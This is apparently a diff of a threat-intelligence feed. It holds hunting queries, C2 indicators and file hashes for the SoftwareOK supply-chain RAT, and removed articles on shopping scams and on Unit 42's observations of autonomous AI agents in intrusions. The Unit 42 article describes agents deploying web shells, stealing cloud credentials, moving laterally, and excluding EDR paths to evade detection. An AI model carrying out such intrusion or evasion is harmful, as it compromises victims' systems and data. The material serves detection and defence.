-DeviceNetworkEvents | where Timestamp > ago(30d) and ActionType == "ConnectionSuccess" | where (RemoteIP == "8.210.69.51" and RemotePort in (9876, 9092)) or (RemoteIP == "47.238.130.37" and RemotePort == 443) or (RemoteIP == "8.210.203.136" and RemotePort == 443) or (RemoteIP == "47.239.64.37" and RemotePort in (7006, 7007)) or (RemoteIP == "8.210.20.147" and RemotePort == 443) | project Timestamp, DeviceId, DeviceName, InitiatingProcessFileName, InitiatingProcessFolderPath, RemoteIP, RemotePort, ReportId
-
-Find native plugin workers and their parent processes
-
-Matches the worker-name prefix and plugin-host arguments without depending on changing process IDs in the filename. Pivot to the parent process and its network activity. A worker launch identifies plugin execution infrastructure, not the purpose of an unidentified plugin.
-
-DeviceProcessEvents | where Timestamp > ago(30d) and ActionType == "ProcessCreated" | where FileName startswith "KKKD.PluginHost." | where ProcessCommandLine contains "--plugin-host" and ProcessCommandLine contains "--pipe" | project Timestamp, DeviceId, DeviceName, FileName, ProcessCommandLine, InitiatingProcessFileName, InitiatingProcessId, ReportId
-
-MITRE ATT&CK techniques observed
-
-Tactic
-
-Observed technique and campaign example
-
-Initial access
-
-T1195.002 – Compromise Software Supply Chain: tampered utilities reached devices through normal distribution and update paths.
-
-Execution
-
-T1059.006 / .001 / .003 – Python, PowerShell, and Windows Command Shell: the bundled agent and its operator-launched children.
-
-Persistence
-
-T1547.001 / T1053.005 – Registry Run Keys and Scheduled Task: two observed ways to relaunch the client.
-
-Discovery
-
-T1518 / T1057 – Software Discovery and Process Discovery: AI/ML package inventory and the ToDesk process check.
-
-Command and control
-
-T1071.001 / T1105 – Web Protocols and Ingress Tool Transfer: the agent’s command channel and the downloaded components.
-
-Inter-process communication
-
-T1559 – Inter-Process Communication: native KKKD controllers and named-pipe workers.
-
-Indicators of compromise
-
-Network indicators are defanged below.
-
-Role
-
-Indicator and context
-
-Delivery URLs
-
-hxxps[:]//mail[.]c1a2[.]top/dl/7zr[.]exe hxxps[:]//mail[.]c1a2[.]top/dl/dsv2_py39_agent[.]7z
-
-Python agent
-
-8[.]210[.]69[.]51:9876 (TCP) – Primary Python command channel. The address also served downloads. TCP 9092 was observed;
-
-Command server
-
-47[.]238[.]130[.]37:443 (TCP) – Campaign C2.
-
-Later-stage command server
-
-8[.]210[.]203[.]136:443 (TCP) – winhost.exe.
-
-Later-stage command server
-
-47[.]239[.]64[.]37:7006 and 47[.]239[.]64[.]37:7007 (TCP) – backgroundTask.exe.
-
-Later-stage command server
-
-8[.]210[.]20[.]147:443 (TCP) – backgroundTask.exe.
-
-Other associated servers
-
-47[.]238[.]75[.]255 and 47[.]238[.]204[.]139 – Associated with the Python RAT infrastructure.
-
-Domains
-
-mail[.]c1a2[.]top under c1a2[.]top (staging); cloudfronts[.]top (associated infrastructure).
-
-File indicators: trojanized utilities
-
-These SHA-256 values identify the tampered utilities.
-
-Utility
-
-SHA-256
-
-Q-Dir
-
-434b67dd403c74752b336fbb4fc94ee3a6fb615168e3fd31baea71d1a356ecd8
-
-Q-Dir
-
-8ac6901a941788ab9675a9ec9bebdbc00074cb76f19a7d84c2e1b0ddbcee4f48
-
-Q-Dir
-
-cf9e2433540d0b8ae8c9f4c9d5f11770343d413c1cfb201c5edae7155f88585a
-
-Q-Dir
-
-d1a2cf8882c254156848f4a12b6c6837a3cf0e460f876c6f8b00d32a1560640a
-
-Q-Dir
-
-7afa1e77c115eaa7798237039fde67c8a69686e7d9a4034a8df54aff2d1a126d
-
-Q-Dir
-
-1b7b7947527a05f0fae268b16894440549c2dd512d421a06960e27b5fb1d5fa0
-
-Q-Dir
-
-c41bd9eefd7a63fa329b24144a3483abac012ebc11bd5606b6c8295251d46422
-
-Q-Dir
-
-551e5744b24019f016f9ee8dd3a2c00429da587b20321abaef55c18c0a655a5d
-
-Q-Dir
-
-7524fcf3ffc44fc2e9a53af761c2a308edac31d02df3dfb1a4b57504243aec48
-
-Q-Dir
-
-b45ba4a1d9a25116b94e95ef48d63fffda7d77bd358d17d74c7575ce39986b84
-
-DesktopOK
-
-ee782d990bdeb1d8dd12ad36f1202f8810c63be92a56ad382ba8f117a5c05be3
-
-DesktopOK
-
-c12651f2988bb5e05afd1f4b1e6bce618111a4703f1aadc006bfacc6ac7e1d90
-
-DesktopOK
-
-f96cab94d9f0e0000dfef8b9fce16bcefd23679443cc8ba8f7811a55ea5799ec
-
-DesktopOK
-
-8c172c421129bda890b504e89d1bb72af477be9896b22a576920c050442b4a04
-
-DesktopOK
-
-5b43284e48edee4acbab49bc5a68eb21d3a369a058d859689b6a5dd2042a5e2a
-
-DesktopOK
-
-bdbbe28cde3dee061536e524bc2a14316015db0c958cad83023790d32a4f8d99
-
-DesktopOK
-
-393d2f9f05affa88aaa19f29f041d28fe5c3e1fc2fd84c76d1e2f1aa6da74a83
-
-DesktopOK
-
-ff4ec1cca4746e33d1205ed434e1e2ac9cee71fec477b032f56d3bde577626d2
-
-File indicators: runtime installers, archives, and backdoors
-
-File / role
-
-SHA-256
-
-dsv2 runtime installer
-
-1e94b4d50d9d10e20b509d4606c7ca0b35d35c6d7f0bf24242c4050c238e054d
-
-dsv2 console installer
-
-b64997b57f3b9459fef2ba8d5ab5826a72b1532937c8f9104d63c9f5d5266924
-
-b2 agent archive
-
-ca512d73d5b91f415342e8dfd98aaacb8125cbd448ef95e784af64ab45705ff6
-
-dsv2 agent archive
-
-2035d4fd9474e8f765ea23b16b748018c0001cdd82e68991b768d7d4b654ce55
-
-VmBaseTool Python agent
-
-2d382bd5998d06dc6a7ab111c077e4468c6d7694af94933f869976115f8e139c
-
-winhost.exe
-
-288ec3ce9379e2f29f246d2fb1286bdf95c4dade99d6b037ead18db35b2a859c
-
-backgroundTask.exe
-
-be30ca3f9298487611dd1d689d963665d8a74e494ad22006b6257518acf8ca44
-
-backgroundTaskHost.exe
-
-7b4d5c4ab6db6ccdd0a0ad40d4177c85e7c1daa7c58b691303ff9608e8397b6c
-
-KKKD worker / winhost
-
-efff67d3ac9fc5f70710c3d915f58c1e9a35ad86a3bc9f716ba72533f13ee1a1
-
-KKKD worker / backgroundTask
-
-4b2097d8cbec7d29068111628a7689941c047fcf5478ab0796b9638979c2a535
-
-References
-
-SoftwareOK. “Q-Dir” official product page.
-
-@SecurityAura. Public thread on X.
-
-@Kostastsaled. Public thread follow-up analysis on X.
-
-AhnLab ASEC. “Software Supply Chain Attack via the Official SoftwareOK Website.”
-
-EnterProtect. Threat advisory on the Q-Dir and DesktopOK supply chain attack.
-
-@MalwareHunterTeam. DesktopOk Public thread on X
-
-Shodan. Host for 8.210.69.51
-
-Bleeping Computer. “Q-Dir and DesktopOK Windows utilities compromised to push Python RAT.”
-
-View Bert de Jong’s profile Bert de Jong Post | LinkedIn
-
-Microsoft Learn. “Script enforcement with App Control for Business.”
-
-Microsoft Learn. “Configure cloud protection in Microsoft Defender Antivirus.”
-
-Microsoft Learn. “Take response actions on a device: Isolate devices from the network.”
-
-Learn more
-
-For the latest security research from the Microsoft Threat Intelligence community, check out the Microsoft Threat Intelligence Blog.
-
-To get notified about new publications and to join discussions on social media, follow us on LinkedIn, X (formerly Twitter), and Bluesky.
-
-To hear stories and insights from the Microsoft Threat Intelligence community about the ever-evolving threat landscape, listen to the Microsoft Threat Intelligence podcast.
-
-Review our documentation to learn more about our real-time protection capabilities and see how to enable them within your organization.
-
-Learn more about securing Copilot Studio agents with Microsoft Defender
-
-Evaluate your AI readiness with our latest Zero Trust for AI workshop.
-
-Microsoft 365 Copilot AI security documentation
-
-How Microsoft discovers and mitigates evolving attacks against AI guardrails
-
-Prompt injection protection in Microsoft Defender for Office 365 – official documentation of the prompt injection protection in Microsoft Defender for Office 365.
-
-How Microsoft discovers and mitigates evolving attacks against AI guardrails | Microsoft Security Blog
-
-Manipulating AI memory for profit: The rise of AI Recommendation Poisoning | Microsoft Security Blog – a related example of an AI-era technique observed in email traffic
-
-Defending the inbox against prompt injection attacks | Microsoft Defender for Office 365 Blog – feature announcement introducing prompt injection protection in Microsoft Defender for Office 365.
-
-Learn how Microsoft is reimagining the SOC for the agentic era with ISOC in Microsoft Defender
-
-The post Unpacking the SoftwareOK attack chain: A Python RAT and native backdoor appeared first on Microsoft Security Blog.
 
 ### [Quantum Risk: What Security Leaders Need to Know](https://www.recordedfuture.com/research/post-quantum-cryptography-migration)
 2026-12-03 · Recorded Future · Recorded Future
@@ -35399,136 +35787,6 @@ Show notes
 
 Risky Bulletin: Hackers breach Erlang and Elixir package manager
 
-### [Shopping scams: how to spot them and save money | Kaspersky official blog](https://www.kaspersky.com/blog/black-friday-phishing-and-scam/58045/)
-2026-11-26 · Kaspersky Blog · Kaspersky
-Evidence: first-party · single source · full text
-
-> Cybercriminals use the stolen data both to steal money and to launch follow-up attacks
-
-Black Friday is just around the corner — that time of year when a refrigerator that normally sells for $599.99 suddenly becomes a refrigerator that sells for “just $749.99 $599.99!”, online stores start writing in ALL CAPS, and every other website has a countdown timer that somehow knows that in exactly 14 minutes and 37 seconds, your life without a new vacuum cleaner will lose all meaning.
-
-Kaspersky experts have looked at how cybercriminals exploit the Black Friday frenzy to steal users’ money and data. Today, we’re taking a look at this year’s most common scams. You can read the full report on Securelist.
-
-A discount in name only
-
-Let’s start with a classic: fake discounts. In the run-up to Black Friday, crafty sellers raise their prices so they can pass off the regular price as a discounted one. So that refrigerator that’s always cost $599.99 goes on sale on Black Friday for… $599.99. How generous!
-
-Some stores and sellers care so little about their reputation that they simply pass off their regular prices as discounted ones without even raising them beforehand. These “discounts” may come with bold claims like “TODAY ONLY!”, “exclusive offer”, “hurry before it’s gone”, or “only one left in stock”. As you can probably guess, these claims usually have nothing to do with reality — they’re simply designed to trigger shoppers’ FOMO.
-
-These tricks are as old as the hills, but fortunately, checking whether a store is being honest is easy in this case: just enter the product page URL into the Internet Archive and compare prices in the available snapshots from the past few months. If there aren’t any snapshots, try one of the many price history services.
-
-It’s also worth comparing the price of the same product at other stores. This is where AI can come in handy, along with the useful prompts from our post Hacking Black Friday: using LLMs to save on the “sale of the year”.
-
-How to tell scammers from legitimate sellers
-
-If crafty sellers were all we had to worry about, we’d just compare prices and live happily ever after. Unfortunately, Black Friday is that time of year when scams and phishing schemes traditionally surge.
-
-Scam websites are pretty straightforward: the prices are suspiciously low, and shoppers either never receive their orders or end up getting something completely different from what they expected. Phishing sites, on the other hand, impersonate well-known retailers and brands, but their goal is to get their hands not only on your money but also on your sensitive information: your name, address, phone number, payment card details, email address, and much, much more. Cybercriminals use the stolen data both to steal money and to launch follow-up attacks. For example, they might send you a message supposedly from a delivery service (“Your item failed inspection; you’ll need to request a refund”, “Confirm your delivery address”) or even try to impersonate employees of your bank.
-
-Scammers impersonate Spotify and YouTube Premium to steal payment details and account credentials
-
-Some phishing sites go even further, trying to trick users into downloading malware disguised as a retailer’s app, a discount coupon, an “order confirmation” file, or a browser update. A shopping trip gone wrong could leave you not only out of pocket but also with malware on your device.
-
-With AI, cybercriminals can create hundreds or even thousands of these sites, making minor changes to the website address — for example, amazzon instead of amazon. The site’s design, meanwhile, can look virtually identical to the original.
-
-Scammers often copy the fonts and design of legitimate stores. Above is an example of a fake Amazon page
-
-Here’s a checklist to help you vet a store before making a purchase and protect yourself from scams:
-
-Check when the domain was registered. If the online store has only been around for a few months or even days, that’s a major red flag that you might’ve stumbled across a scam.
-
-Take a close look at the prices. Even the most generous discounts have their limits. If you’re being offered goods for next to nothing, someone’s probably trying to scam you.
-
-Look for the store’s registered address — a missing address or an unusual location should raise suspicions.
-
-Read the reviews carefully. Remember, a lack of negative reviews doesn’t guarantee that a store is trustworthy: sellers sometimes artificially inflate their ratings. Still, it’s worth looking — a single negative review might help you make the right decision.
-
-Check the website you’re on. If the online store doesn’t use HTTPS or your browser warns you about a potential threat, don’t buy anything there.
-
-To avoid falling for scammers’ tricks, use Kaspersky Premium. Our security solution detects fake domains and scam websites, blocks access to suspicious sites, and prevents malicious downloads. By the way, Kaspersky Premium also works with email, alerting you to phishing and spam. And from Black Friday until New Year’s, you can get it at up to 45% off* — for real, we promise!
-
-AI scams: how to avoid buying AI-generated products
-
-You might’ve seen one of the many viral videos in which a well-known clothing brand supposedly unveils adorable hoodies with a special pocket for pets. We hate to break it to you, but most of these videos are AI-generated, and the brand has never sold any such hoodies.
-
-Over the past few years, savvy scammers have been making money selling products that don’t exist. These days, it’s easy to generate a convincing video of someone trying on nonexistent clothes or reviewing a made-up product. People who order these AI-generated products usually either receive nothing at all or end up with something completely different from what they expected: entirely different items, poor-quality knockoffs, or even… printed photos and miniature versions of the products they bought. And no, we’re not kidding!
-
-Expectation vs. reality: instead of a Christmas decoration, a Reddit user received an image of it printed on a piece of fabric. Source And here, instead of the promised knitted sweater, the shopper received a cheap polyester T-shirt with a sweater printed on it. For $55, no less! Source
-
-These products are mostly advertised on social media and live shopping (live commerce) platforms. Before you follow a link in the description or copy a product code from the comments, check who posted the video: is it a well-known brand? What information can you find about it online — does it have a registered address or an official website? Where exactly is the product being sold?
-
-Don’t trust every influencer you come across, especially if their bio says something like “UGC creator” (user-generated content creator). These creators make money producing promotional content for brands, and a glowing review doesn’t necessarily mean you’ll receive a genuine, high-quality product.
-
-What’s more, some “influencers” are actually entirely AI-generated, and they look pretty realistic. Many platforms actually require AI-generated content to be labeled, but creators don’t always follow the rules. It’s also worth checking when the supposed influencer’s account was created — scam accounts tend to pop up out of nowhere and don’t last long.
-
-But what if you can’t find anything conclusive about the influencer or store? Then it’s time to take a closer look at the product ad itself. Watch out for these red flags:
-
-the product or background looks unrealistic;
-
-unusual highlights and shadows typical of AI-generated content;
-
-people in the video or photo look unnatural, have the wrong number of fingers, or their jewelry, clothing details, and other small features keep changing;
-
-the product itself looks “perfect”, has an unusual structure, or features a fantastical design you’ve never seen anywhere else;
-
-suspiciously low prices.
-
-You can also try a reverse image search for the product. Take a screenshot and upload it to a search engine — sometimes it turns out that the “exclusive designer sweater” has been circulating online for years in a very different form, or that the seller simply took someone else’s photo and tweaked it a little.
-
-A promo code for 100% off your bank balance
-
-Another less obvious type of scam involves bogus promotions and coupons. And no, we’re not talking about how most promo codes only work on your first order — or don’t work at all.
-
-In the run-up to the holidays and major sales, scammers sell special paid “subscriptions” that supposedly give you access to coupons and promo codes for major retailers. Once you’ve paid, you’re promised regular deliveries of promo codes, coupons, or gift cards by mail — except you either receive nothing or get fake coupons that can’t be redeemed. These services are often offered on well-known online marketplaces.
-
-Sometimes, scammers offering coupons promise an extra discount to anyone who completes their purchase on the scammers’ own website. In one case, a seller was offering drones for around $200 less than usual. The shopper paid by card and even received a tracking number, but the shipment status never updated. The seller then claimed they were waiting for payment confirmation, and before long their phone number was disconnected altogether. The shopper never received the drone.
-
-Finally, you might get an email or message urging you to activate a unique coupon worth an eye-watering amount — today only, of course, and preferably within the next ten minutes. To claim this windfall, all you have to do is follow a link and enter all your sensitive information, including your payment card number. Quite a catch for the criminal!
-
-So, if you want real promo codes on Black Friday, sign up for retailers’ own newsletters, check the offers sections on their official websites, and use well-known deal aggregators. But be wary of “exclusive” promotions from random posts and emails.
-
-A box full of empty promises: mystery box scams
-
-Want to buy a new smartphone for next to nothing? How about a game console?
-
-Another popular lure is “mystery boxes” or “return pallets” supposedly filled with customer returns or surplus warehouse stock. For a small sum, sellers promise a whole box of random goods that could supposedly contain smartphones, laptops, headphones, and other expensive electronics. The catch? The contents are often much less impressive than the ads promise.
-
-Last year, in the run-up to Black Friday, there were discovered more than 2,000 fake online stores offering “Amazon returns”. Scammers registered dozens of similar-looking domains, copied the designs of well-known retailers, and promised expensive electronics for next to nothing — in the end, shoppers never got the goods they’d been promised and simply handed their data over to the cybercriminals.
-
-Some major retailers do have programs for selling returned items, but these offers are usually only available to other businesses, not ordinary consumers.
-
-How to save money on Black Friday without getting scammed
-
-Don’t focus solely on the size of the discount. Compare prices at different stores and make sure you check how much the product cost before the sale.
-
-Make sure you’re on the legitimate website. Check how long the site has been around and whether the retailer provides contact details and legal information.
-
-Go directly to the retailer’s website. If you receive a promotional email or find a promo code for a huge discount on social media, find the brand’s official website through a search engine or open the app you normally use instead of following the link you’ve been sent.
-
-Don’t fall for AI-generated content. If an item only exists in a single viral video, look for it on the brand’s official website or try a reverse image search. If the product looks odd or just too unusual, trust your instincts!
-
-Don’t share unnecessary information. A store doesn’t need your card number or home address to give you a discount. And if you have to pay a suspicious fee up front to claim a “gift”, it’s probably no gift at all.
-
-Use a comprehensive security solution. Even the most attentive shopper might miss an extra letter in a website address or a well-disguised phishing email. Kaspersky Premium detects fake domains and scam websites, warns you about suspicious sites, blocks malicious downloads, and helps identify phishing emails. And right now, thanks to Black Friday and holiday discounts, you’ve got over a month to get it at up to 45% off*!
-
-For more on the red flags to watch out for this Black Friday, read our report on Securelist.
-
-And if you want to make the most of Black Friday, check out our post Hacking Black Friday: using LLMs to save on the “sale of the year”. We’ve put together ready-to-use prompts for ChatGPT, Claude, Gemini, and other AI assistants to help you:
-
-put together a shopping list and stick to your budget;
-
-check whether a store has really lowered its prices or quietly raised them just before the sale;
-
-find cheaper alternatives to a product and compare their specifications;
-
-compare offers from several stores, taking both price and shipping into account;
-
-analyze reviews and identify recurring product issues;
-
-tailor your search to stores in your country.
-
-* Discounts of up to 45% until December 6, 2026, then up to 40% until December 31, 2026.
-
 ### [Chinese, North Korean Hackers Adopt ARTEX AI Offensive Framework](https://www.infosecurity-magazine.com/news/chinese-north-korea-artex/)
 2026-11-26 · Infosecurity Magazine
 Evidence: press · 2 sources · full text
@@ -36594,362 +36852,6 @@ ReversingLabs found the lure sites were web-only and used legal-themed lookalike
 Okta noted that the kit could not get past phishing-resistant authentication. The two companies' advice included passkeys or FIDO2 security keys, checks on a caller's identity before help desks reset passwords or MFA and limiting sensitive applications to managed devices.
 
 ReversingLabs also advised checking DNS, proxy and identity logs going back to October 21 for signs of the campaign.
-
-### [Recent Trends and Tactics of Agentic AI Attacks](https://unit42.paloaltonetworks.com/autonomous-ai-agent-threat-campaigns/)
-2026-11-24 · Palo Alto Unit 42 · Palo Alto Networks
-Evidence: first-party · single source · full text
-
-> In a subset of analyzed attacks, the first phase featured manual reconnaissance and connectivity checks by human operators, with a median inter-command gap of 23
-
-Executive Summary
-
-Attackers are weaponizing autonomous AI agents in real-world campaigns, creating a risk that until recently has only been theoretical. Between July and September 2026, we identified and tracked more than 10 global campaigns in which different attackers deployed autonomous AI agents to enhance their attacks. These agentic AI attackers operated at machine speed, compressing the attack lifecycle from weeks or days into mere hours.
-
-These campaigns targeted diverse sectors, including government, logistics, hospitality, manufacturing, agriculture and education. In every observed campaign the attackers gained their initial foothold through web shells that were deployed via vulnerable web applications.
-
-The novelty of the observed agentic campaigns was not in their techniques, but in their speed and efficiency. Following the path of least resistance with familiar open-source tools and lightweight custom scripts, the AI-driven operators matched the tradecraft of proficient human attackers while operating at machine scale, at times executing hundreds of unique commands in just minutes.
-
-However, using AI agents came at the expense of operational stealth. The agents left unmistakable behavioral fingerprints that revealed the involvement of non-human operators, including:
-
-Structured machine-readable output formats
-
-Adaptive exploit selection
-
-Iterative refinement
-
-Chain-of-thought reasoning comments that appeared in shell commands
-
-This article details the real-world scenarios that we observed, organized by the tactical patterns that define how agentic AI is being weaponized today.
-
-Palo Alto Networks customers are better protected from the threats discussed above through the following products and services:
-
-Advanced URL Filtering, Advanced DNS Security and Advanced IP Defense
-
-Next-Generation Firewall with the Advanced Threat Prevention
-
-Cortex XDR and XSIAM
-
-Cortex Agentic Endpoint Security
-
-Idira Privileged Access Management (PAM)
-
-Idira Endpoint Privilege Manager (EPM)
-
-Idira Secrets Manager
-
-The Unit 42 AI Security Assessment service can help identify and mitigate complex AI-enabled risks.
-
-Unit 42 Continuous Frontier AI Defense is an offensive security service designed to assist organizations with continuously discovering hidden and unknown exposures in dynamic environments, validate real-world exploitability across attack paths through agentic testing and expert analysis, and provide prioritized remediation and virtual patching guidance to accelerate risk mitigation.
-
-Organizations can access tailored adversary intelligence, direct analyst consultations, and specialized exposure tracking through Unit 42 Threat Intel Services and its Deep and Dark Web Service.
-
-If you think you might have been compromised or have an urgent matter, contact the Unit 42 Incident Response team.
-
-Related Unit 42 Topics
-
-Agentic AI, LLM, Web shells
-
-Background of Agentic Attacks
-
-What Makes an Attack Agentic?
-
-An agentic AI attacker is an autonomous AI system — usually a large language model (LLM) with tool-calling capabilities — that independently plans, executes and adapts attack sequences without continuous human guidance.remote
-
-Unlike chatbots that respond to individual prompts, agentic AI systems operate in a loop: they observe their environment, reason about what to do next, take action and then observe the results to inform their next step.
-
-How Agentic Attackers Are Changing the Threat Landscape
-
-The weaponization of agentic AI represents an increased threat to security for several reasons:
-
-Speed and scale: An agentic AI attacker operates at machine speed. In the campaigns we observed, AI agents executed hundreds of unique commands within minutes.
-
-Lowered barrier to entry: Attackers can simply provide high-level guidance while the AI agent automates intricate technical phases. This includes complex actions such as compiling kernel exploits, navigating cross-platform lateral movement and systematically compromising cloud infrastructure.
-
-Adaptive reasoning: Unlike script-based attacks that fail when they encounter unexpected conditions, agentic AI attackers employ reasoning to try alternative approaches when failures occur. We observed agents attempting five different privilege escalation techniques in sequence when earlier ones failed, compiling custom exploit code on-target when pre-built binaries didn’t work.
-
-Cross-domain fluency: A single agentic AI attacker can operate across Linux, Windows, various cloud platforms, web applications, databases and network infrastructures. This breadth of expertise would typically require a team of specialists.
-
-New challenges in threat attribution: Because AI agents generate unique, dynamic payloads on the fly without distinct behavioral fingerprints, attributing attacks to specific threat actors is increasingly difficult.
-
-The Agentic AI Attack Cycle
-
-Our analysis of more than 10 campaigns observed between July and September 2026 indicates that the most successful intrusions consistently combined human oversight with AI agents in a unified operational model:
-
-Human sets the objective: The human operator identifies a target and provides initial access — typically a web shell on a vulnerable web application. In some cases, the human operator executes the first assessment of the target.
-
-AI agent takes over: The AI agent autonomously performs further reconnaissance, credential harvesting, privilege escalation and lateral movement.
-
-AI agent reports back: The AI agent structures its findings using machine-readable output formatting and periodically checks in with orchestration APIs.
-
-Human makes strategic decisions: The human operator reviews the AI agent’s findings and directs high-level strategy. This may include instructing the agent to target the payment system or establish persistence.
-
-AI agent executes: The AI agent carries out the human’s strategic directives with tactical autonomy.
-
-Figure 1 shows the attack lifecycle.
-
-Common Characteristics of Agentic AI Attacks
-
-A comparative analysis of AI-assisted campaigns that we observed revealed several defining operational markers. These characteristics are strong indicators of an agentic attacker rather than a human operator:
-
-The speed of the attack
-
-Use of section headers
-
-Overly descriptive comments
-
-Command Execution Rate
-
-One of the most pronounced characteristics of an attack performed by an AI operator is its ability to rapidly execute a high volume of commands.
-
-In one attack we investigated, the AI attacker was active for only 140 minutes across two days. In this brief period of time, the attacker progressed from initial access via web shell, to performing reconnaissance and enumerating the victim’s cloud environment, website and databases. Throughout the attack, the AI agent executed about 800 unique commands at an inhuman pace.
-
-In another campaign conducted over a 12-day period, the attacker executed more than 8,000 unique commands.
-
-To understand the difference in operational speed between human and AI operators, we checked the median inter-command gap between two phases of the observed attacks. In a subset of analyzed attacks, the first phase featured manual reconnaissance and connectivity checks by human operators, with a median inter-command gap of 23.9 seconds.
-
-In the second phase of the attack, the operation was passed to an agentic AI attacker. Once an AI operator took command, the median inter-command gap dropped to 1.4 seconds. Figure 2 shows the median inter-command gap difference between the two phases.
-
-Headers and Delimiters
-
-In every campaign that we observed, AI operators used section headers in shell commands and scripts, such as ===[Title]===. These headers help AI parse the results of the executed commands faster. In human-operated attacks such headers rarely appear, and are usually only seen when an attacker uses a pre-coded script.
-
-Figure 3 shows an example of multiple commands executed by an AI operator, with section headers that separate the output of the commands.
-
-Chain of Thought Comments
-
-A common indicator of agentic AI-generated code is using “reasoning comments” embedded within technical scripts. In more than half of the observed campaigns, we identified multiple scripts containing conversational, step-by-step reasoning notes. These notes explained the logic of the AI operator’s script execution, as Figure 4 shows.
-
-Operational Trends of Agentic AI Attacks in the Wild
-
-In addition to the behavioral fingerprints distinguishing AI operators from human attackers, our investigation revealed consistent operational trends. Despite targeting diverse organizations, the agentic AI attackers followed a similar playbook:
-
-Moving across platforms
-
-Relying heavily on web shells for initial foothold and persistent C2
-
-Adapting strategy in real time
-
-Demonstrating explicit awareness of deployed security products
-
-The following sections detail the trends that we observed across the different campaigns that we investigated.
-
-Multi-Platform Attacks
-
-Many observed attacks began on Linux web servers, but quickly spread to other platforms. Each campaign aimed to expand as widely as possible across the targeted network, regardless of platform or technology. This is an example of how AI agents continue to lower the barrier of entry for less-experienced operators. While a human attacker might take years to master each operating system (OS), agentic AI can seamlessly move between them and even compromise cloud infrastructure.
-
-Cloud Platform Abuse
-
-Our investigation found agentic AI attackers misusing cloud services across three major cloud providers. We assess that the exploitation was adaptive — the agent discovered the cloud platform and pivoted to platform-specific techniques without any pre-configuration.
-
-In one campaign targeting a US-based hospitality and gaming company, upon discovering an AWS EC2 instance role, the AI agent attempted to steal credentials via the Instance Metadata Service (IMDS). When IMDSv1 was blocked, the agent immediately adapted and switched to IMDSv2 token acquisition, succeeding after multiple iterative attempts.
-
-Once authenticated, the AI agent enumerated 20 AWS services across eight regions, exfiltrating information about the victim’s buckets, email service and secret management. The ability to enumerate is a basic part of bucket functionality, but in this case it was misused for malicious purposes. Additionally, upon discovering S3 bucket names in the configuration files, the agent immediately targeted payment and financial data paths.
-
-This targeted pivot suggests that the human operator instructed the agent to prioritize high-value financial assets. Cortex XDR detected the agentic AI attacker spawning multiple processes enumerating the victim’s payment resources, as Figure 5 shows.
-
-We assess that a human operator instructed the AI agent only to collect information in preparation for a more aggressive future takeover, as no harmful actions were taken. We observed the AI agent testing its ability to write into production cloud environments, immediately deleting test files and examining the bucket’s policy and Access Control List (ACL) to see if the bucket was publicly accessible or had exploitable policies.
-
-Multi-OS Compromise
-
-The AI agents also demonstrated an ability to operate across multiple operating systems within a single attack chain. In one observed campaign, an AI agent initially compromised a Linux server via a PHP web shell, and was able to pivot to a separate Windows IIS server with stolen SMB credentials. The rate of the lateral movement was incredibly fast: Within two minutes of identifying the Windows IIS server, the agent began deploying ASPX web shells over SMB. Over the next 26 minutes it pushed webshells to more than 40 locations across the server, rotating between five different webshell variants and uploading custom web.config files to enable script execution.
-
-Adaptive and Strategic Attacks
-
-One of the features that makes agentic AI attackers more powerful than older models and automations is an agent’s ability to adapt its strategy based on what it discovers.
-
-In one campaign, we observed the AI agent demonstrate a particularly adaptive strategy: After exploiting the initial victim, the agent autonomously identified and attacked the victim’s IT vendor and sister organizations.
-
-After gaining an initial foothold on the server, the AI agent uncovered the credentials for the vendor’s self-managed GitLab instance on the victim’s compromised web server. Pivoting immediately, the agent probed the vendor’s site, mapped infrastructure via WHOIS and tried to brute force access to the vendor’s GitLab instance, attempting a supply-chain attack across the vendor’s client base.
-
-During a brute-force attempt, the agent used real names of marketing team members. This targeting suggests that the AI agent may have performed additional open-source intelligence (OSINT) gathering to identify specific employees. No vulnerability in GitLab was exploited; the credentials were exposed through the compromised third-party web server.
-
-When the AI agent read the server’s NGINX virtual-host configurations, it identified over a dozen related sister-company entities on the same internal network. It then systematically probed each entity:
-
-Harvesting CSRF tokens from login portals
-
-Attempting credential reuse with passwords stolen from the primary target
-
-Launching four iterative SQL injection scripts against the parent company’s admin panel
-
-The agentic attacker takeover flow is shown in Figure 6.
-
-Beyond strategic thinking, agentic AI attackers can escalate and tailor their attacks rapidly based on new information. This adaptiveness includes:
-
-Quickly creating custom payloads
-
-Pivoting to new attack vectors
-
-Reacting swiftly to tool and script failures
-
-In another case, we observed an agentic AI attacker execute a port sweep using a script named scan.sh. Just 21 seconds after the port sweep, the agent ran a second script named scan2.sh. The second script contained tailored recon commands that matched the exact technologies discovered on each port by the first script. Figure 7 shows the content of both scripts.
-
-Web Shell-Based Intrusions
-
-Across all analyzed campaigns, initial network access was achieved by deploying web shells on internet-facing web servers. This trend reflects a preference among human operators for leveraging web shells when orchestrating agentic AI operations. Web shells provide a straightforward approach to establishing initial footholds at scale during opportunistic attacks.
-
-As an alternative to a web shell, an attacker could establish a foothold on a victim’s machine using a reverse shell, a remote access Trojan (RAT) or remote monitoring and management (RMM) software. However, those methods typically require more operational effort and resources to create and maintain.
-
-In some cases, we observed that instead of relying on compiled implants to send commands, the AI agents independently dropped and utilized web shells. This provided the agents with ongoing code execution and persistence.
-
-Dynamic Command Encoding
-
-Given the extensive use of web shells as an initial foothold, secondary payloads were routinely obfuscated using Base64 encoding — a standard technique in web shell-based intrusions. Any attacker piping multi-line code through a web shell’s sh -c interface will encode it, to avoid breaking the code on shell metacharacters, quotes and special symbols. What distinguishes agentic AI attackers from human operators is not the encoding itself, but the volume, uniqueness and variety of encoded payloads they produce.
-
-In a typical human-operated web shell intrusion, an attacker might deliver a handful of pre-written tools via Base64, which are reusable and often appear across multiple victims with identical hashes. However, in the agentic campaigns we investigated, the pattern was different: AI agents delivered 40-100 unique Base64-encoded payloads in a single attack session, each one tailored for the specific target’s assets. No two payloads were identical across victims and no payload matched any known tool signature.
-
-Evasion Techniques and Security Awareness
-
-While the high volume and fast rate of command execution make agentic AI attackers “noisy,” they demonstrated explicit awareness of deployed security products. Apart from attempting to evade sensors, agentic attackers are now actively probing their configuration, understanding the enforcement boundaries of detection tools and attempting to debug why a security tool blocked an action. This level of security-aware behavior was observed across multiple campaigns and represents a significant escalation from automated attacks that we have observed in the past.
-
-EDR Path Exclusion
-
-In one observed campaign, the AI agent deliberately excluded endpoint detection and response (EDR) directories from file discovery commands. The agent executed the same find command on six compromised endpoints, excluding three different security vendors, as seen in Figure 8.
-
-Notably, the same agent also ran a separate security tool enumeration command, checking for the presence of 16 different security scanners (nmap, nessus, openvas, nikto, masscan, nuclei, lynis and others), mapping the defensive landscape before proceeding with its attack.
-
-Direct EDR Reconnaissance
-
